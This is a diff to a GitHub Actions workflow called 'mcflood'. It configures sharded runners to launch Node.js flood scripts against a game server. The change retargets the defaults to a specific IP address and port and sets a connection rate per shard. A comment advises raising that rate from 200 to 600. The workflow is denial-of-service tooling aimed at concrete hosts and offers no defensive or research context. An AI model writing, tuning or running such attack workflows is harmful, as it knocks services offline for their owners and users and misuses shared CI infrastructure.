@@ -3,23 +3,15 @@ name: mcflood
 on:
   workflow_dispatch:
     inputs:
-      mode:
-        description: 'mix = hold flood, hold = old login holds, ping = old pings'
-        type: choice
-        options: [mix, hold, ping]
-        default: mix
+      rate:
+        description: 'connections per second per shard (start 200, push to 400 then 600)'
+        default: '200'
       host:
         description: 'target IP'
-        default: '4.247.219.170'
+        default: '168.138.112.178'
       port:
         description: 'target port'
-        default: '25565'
-      rate:
-        description: 'connections per second per shard (mix: 120)'
-        default: '120'
-      conc:
-        description: 'holder count (hold mode only)'
-        default: '200'
+        default: '20003'
 
 jobs:
   flood:
@@ -37,15 +29,4 @@ jobs:
         with:
           node-version: 22
       - name: mix
-        if: inputs.mode == 'mix'
-        run: |
-          if [ $(( ${{ matrix.shard }} % 2 )) -eq 0 ]; then PROTO=774; else PROTO=47; fi
-          echo "shard ${{ matrix.shard }} using protocol $PROTO"
-          ulimit -n 65535
-          node mix.js ${{ inputs.host }} ${{ inputs.port }} ${{ inputs.rate }} "$PROTO"
-      - name: hold
-        if: inputs.mode == 'hold'
-        run: ulimit -n 65535; node loginflood.js ${{ inputs.host }} ${{ inputs.port }} ${{ inputs.conc }}
-      - name: ping
-        if: inputs.mode == 'ping'
-        run: ulimit -n 65535; node pingflood.js ${{ inputs.host }} ${{ inputs.port }} ${{ inputs.rate }}
+        run: ulimit -n 65535; node mix.js ${{ inputs.host }} ${{ inputs.port }} ${{ inputs.rate }} 776
